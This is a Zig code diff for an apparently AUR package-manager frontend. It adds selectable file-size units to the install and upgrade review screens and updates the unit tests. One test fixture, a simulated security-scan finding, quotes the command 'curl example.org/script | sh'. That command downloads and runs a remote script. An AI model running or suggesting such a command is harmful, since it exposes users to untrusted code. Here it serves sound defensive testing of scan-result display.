@@ -12,6 +12,7 @@ const highlight = @import("components/source_highlight.zig");
 const PkgBuild = @import("../models/pkgbuild.zig").PkgBuild;
 const translations = @import("../services/translations.zig");
 const copy = @import("../i18n/copy.zig");
+const detail_format = @import("components/detail_format.zig");
 
 // Only unwrap the CLI's known diff presentation tags; source files remain literal.
 fn diffText(line: []const u8) []const u8 {
@@ -136,7 +137,7 @@ pub const Document = struct {
         return finish(&arena, &lines);
     }
 
-    pub fn fromQuestionForAction(allocator: std.mem.Allocator, question: operation.Question, action: operation.Action) !Document {
+    pub fn fromQuestionForAction(allocator: std.mem.Allocator, question: operation.Question, action: operation.Action, display: detail_format.FileSizeDisplay) !Document {
         var arena = std.heap.ArenaAllocator.init(allocator);
         errdefer arena.deinit();
         const alloc = arena.allocator();
@@ -214,10 +215,10 @@ pub const Document = struct {
                     try prose(alloc, &lines, text, &remaining);
                 }
                 if (request.total_download_size) |size| {
-                    try prose(alloc, &lines, try copy.format(alloc, translations._("Download: {d} bytes"), &.{.{ .int = size }}), &remaining);
+                    try prose(alloc, &lines, try copy.format(alloc, translations._("Download: {s}"), &.{.{ .str = try detail_format.formatSizeDisplay(alloc, display, @as(i128, size)) }}), &remaining);
                 }
                 if (request.net_installed_size) |size| {
-                    try prose(alloc, &lines, try copy.format(alloc, translations._("Installed size change: {d} bytes"), &.{.{ .signed = size }}), &remaining);
+                    try prose(alloc, &lines, try copy.format(alloc, translations._("Installed size change: {s}"), &.{.{ .str = try detail_format.formatSizeDisplay(alloc, display, @as(i128, size)) }}), &remaining);
                 }
             },
             inline .select_one, .select_many => |request| {
@@ -727,7 +728,7 @@ test "operation reviews bound large files diffs and line counts without failing"
         .{ .pkgbuild = .{ .question_id = "2", .package_name = "test", .old_pkgbuild = "", .new_pkgbuild = "", .diff_lines = &.{large} } },
         .{ .pkgbuild = .{ .question_id = "3", .package_name = "test", .old_pkgbuild = "", .new_pkgbuild = many_lines } },
     }, 0..) |question, index| {
-        var document = try Document.fromQuestionForAction(allocator, question, .upgrade);
+        var document = try Document.fromQuestionForAction(allocator, question, .upgrade, .megabytes);
         defer document.deinit();
         try std.testing.expect(std.mem.startsWith(u8, document.lines[0], "Some content could not be displayed."));
         try std.testing.expect(document.lines.len <= 100_001);
@@ -764,7 +765,7 @@ test "preview and operation review share highlighting without changing source or
         .diff_lines = &.{ "--- old/PKGBUILD", "+++ new/PKGBUILD", "@@ -1 +1 @@", "-pkgver=1", "+pkgver=2" },
         .warnings = &.{},
         .source_files = &.{.{ .name = "demo.install", .content = "post_install() { echo ok; }" }},
-    } }, .upgrade);
+    } }, .upgrade, .megabytes);
     defer review.deinit();
     var addition = false;
     var deletion = false;
@@ -835,7 +836,7 @@ test "wrapped diff continuations retain addition and removal colors" {
         .diff_lines = &.{ "+a long addition that wraps across several rows", "-a long removal that wraps across several rows" },
         .warnings = &.{},
         .source_files = &.{},
-    } }, .upgrade);
+    } }, .upgrade, .megabytes);
     defer document.deinit();
     var checked: usize = 0;
     for (document.rows, 0..) |item, index| {
@@ -861,19 +862,19 @@ test "PKGBUILD review selects diff or full source without repeating revisions" {
         .warnings = &.{},
         .source_files = &.{},
     } };
-    var diff = try Document.fromQuestionForAction(std.testing.allocator, review, .upgrade);
+    var diff = try Document.fromQuestionForAction(std.testing.allocator, review, .upgrade, .megabytes);
     defer diff.deinit();
     const diff_text = try std.mem.join(std.testing.allocator, "\n", diff.lines);
     defer std.testing.allocator.free(diff_text);
     try std.testing.expect(std.mem.indexOf(u8, diff_text, "+changed=2") != null);
     try std.testing.expect(std.mem.indexOf(u8, diff_text, "old_only") == null);
     try std.testing.expect(std.mem.indexOf(u8, diff_text, "new_only") == null);
-    var install = try Document.fromQuestionForAction(std.testing.allocator, review, .install);
+    var install = try Document.fromQuestionForAction(std.testing.allocator, review, .install, .megabytes);
     defer install.deinit();
     try std.testing.expectEqual(@as(usize, 3), install.lines.len);
     try std.testing.expect(std.mem.endsWith(u8, install.lines[2], "new_only=2"));
     review.pkgbuild.old_pkgbuild = "";
-    var fresh = try Document.fromQuestionForAction(std.testing.allocator, review, .upgrade);
+    var fresh = try Document.fromQuestionForAction(std.testing.allocator, review, .upgrade, .megabytes);
     defer fresh.deinit();
     const fresh_text = try std.mem.join(std.testing.allocator, "\n", fresh.lines);
     defer std.testing.allocator.free(fresh_text);
@@ -889,7 +890,7 @@ test "PKGBUILD review selects diff or full source without repeating revisions" {
     // Missing diff data must still allow inspection of the proposed source.
     review.pkgbuild.old_pkgbuild = "old_only=1";
     review.pkgbuild.diff_lines = &.{};
-    var fallback = try Document.fromQuestionForAction(std.testing.allocator, review, .upgrade);
+    var fallback = try Document.fromQuestionForAction(std.testing.allocator, review, .upgrade, .megabytes);
     defer fallback.deinit();
     const fallback_text = try std.mem.join(std.testing.allocator, "\n", fallback.lines);
     defer std.testing.allocator.free(fallback_text);
@@ -902,7 +903,7 @@ test "transaction review groups dependencies without source code gutters or wire
         \\{"$kind":"q.transaction","QuestionId":"1","QuestionText":"Proceed with AUR package installation?","Action":"install","Packages":[{"Name":"foot-git","Version":"1.2","Repository":"AUR","Source":"aur","Role":"requested"},{"Name":"scdoc","Repository":"extra","Source":"repository","Role":"build_dependency"},{"Name":"wayland-protocols","Repository":"extra","Source":"repository","Role":"build_dependency"},{"Name":"check","Source":"repository","Role":"check_dependency"},{"Name":"future","Source":"custom","Role":"future_role"}]}
     );
     defer message.deinit();
-    var document = try Document.fromQuestionForAction(std.testing.allocator, message.value.question, .upgrade);
+    var document = try Document.fromQuestionForAction(std.testing.allocator, message.value.question, .upgrade, .megabytes);
     defer document.deinit();
     const text = try std.mem.join(std.testing.allocator, "\n", document.lines);
     defer std.testing.allocator.free(text);
@@ -920,6 +921,27 @@ test "transaction review groups dependencies without source code gutters or wire
     }
 }
 
+test "transaction totals honor FileSizeDisplay including negative net changes" {
+    var message = try operation.decodeJson(std.testing.allocator,
+        \\{"$kind":"q.transaction","QuestionId":"1","QuestionText":"Proceed?","Action":"install","Packages":[{"Name":"demo","Repository":"extra","Source":"repository","Role":"requested"}],"TotalDownloadSize":192243668,"NetInstalledSize":-23430335}
+    );
+    defer message.deinit();
+    const cases = [_]struct { display: detail_format.FileSizeDisplay, download: []const u8, net: []const u8 }{
+        .{ .display = .bytes, .download = "Download: 192243668 B", .net = "Installed size change: -23430335 B" },
+        .{ .display = .megabytes, .download = "Download: 183.34 MiB", .net = "Installed size change: -22.34 MiB" },
+        .{ .display = .gigabytes, .download = "Download: 0.18 GiB", .net = "Installed size change: -0.02 GiB" },
+        .{ .display = .auto, .download = "Download: 183.34 MiB", .net = "Installed size change: -22.34 MiB" },
+    };
+    for (cases) |case| {
+        var document = try Document.fromQuestionForAction(std.testing.allocator, message.value.question, .upgrade, case.display);
+        defer document.deinit();
+        const text = try std.mem.join(std.testing.allocator, "\n", document.lines);
+        defer std.testing.allocator.free(text);
+        try std.testing.expect(std.mem.indexOf(u8, text, case.download) != null);
+        try std.testing.expect(std.mem.indexOf(u8, text, case.net) != null);
+    }
+}
+
 test "dependency choices preserve answer indices without source line numbers" {
     var options = [_]operation.Option{
         .{ .index = 0, .name = "check-docs", .description = "Documentation", .is_installed = false, .is_selected = false },
@@ -930,7 +952,7 @@ test "dependency choices preserve answer indices without source line numbers" {
         .{ .select_one = .{ .question_id = "provider", .prompt = "Select a provider", .options = &options } },
     };
     for (questions) |question| {
-        var document = try Document.fromQuestionForAction(std.testing.allocator, question, .upgrade);
+        var document = try Document.fromQuestionForAction(std.testing.allocator, question, .upgrade, .megabytes);
         defer document.deinit();
         const text = try std.mem.join(std.testing.allocator, "\n", document.lines);
         defer std.testing.allocator.free(text);
@@ -979,7 +1001,7 @@ test "install review presents owned colored scan findings before source and keep
     var message = try operation.decodeJson(std.testing.allocator,
         \\{"$kind":"q.pkgbuilddiff","QuestionId":"301","PackageName":"demo","OldPkgbuild":"","NewPkgbuild":"pkgname=demo","Warnings":[{"Tool":"script-scan","Severity":"Critical","Hook":"post_install","Message":"Downloads and executes a script","MatchedLine":"curl example.org/script | sh"},{"Tool":"homograph","Severity":"Warning","Hook":"build","Message":"Confusable character","MatchedLine":"printf \u001b[31m"}],"SourceFiles":{"demo.install":"post_install() { echo review; }"}}
     );
-    var document = try Document.fromQuestionForAction(std.testing.allocator, message.value.question, .install);
+    var document = try Document.fromQuestionForAction(std.testing.allocator, message.value.question, .install, .megabytes);
     defer document.deinit();
     message.deinit(); // The review document owns every displayed field.
     try std.testing.expectEqualStrings("Security scan: 2 findings, 1 critical finding.", document.lines[0]);
@@ -1010,17 +1032,17 @@ test "install review presents owned colored scan findings before source and keep
 
 test "review distinguishes no findings from unavailable scans without adding scan status to previews" {
     var question: operation.Question = .{ .pkgbuild = .{ .question_id = "1", .package_name = "demo", .old_pkgbuild = "", .new_pkgbuild = "pkgname=demo", .scan_reported = true } };
-    var clean = try Document.fromQuestionForAction(std.testing.allocator, question, .install);
+    var clean = try Document.fromQuestionForAction(std.testing.allocator, question, .install, .megabytes);
     defer clean.deinit();
     try std.testing.expectEqualStrings(translations._("Security scan: no findings reported by the CLI."), clean.lines[0]);
     question.pkgbuild.scan_reported = false;
-    var missing = try Document.fromQuestionForAction(std.testing.allocator, question, .install);
+    var missing = try Document.fromQuestionForAction(std.testing.allocator, question, .install, .megabytes);
     defer missing.deinit();
     try std.testing.expectEqualStrings(translations._("Security scan: results not supplied by the CLI."), missing.lines[0]);
     for ([_][]const u8{ "Info", "Unrecognized" }, [_]u8{ 6, 3 }) |severity, color| {
         const warnings = [_]operation.Warning{.{ .Severity = severity, .Message = "Preserve this finding" }};
         question.pkgbuild.warnings = &warnings;
-        var findings = try Document.fromQuestionForAction(std.testing.allocator, question, .install);
+        var findings = try Document.fromQuestionForAction(std.testing.allocator, question, .install, .megabytes);
         defer findings.deinit();
         try std.testing.expectEqual(color, findings.rows[0].spans[0].style.fg.index);
     }
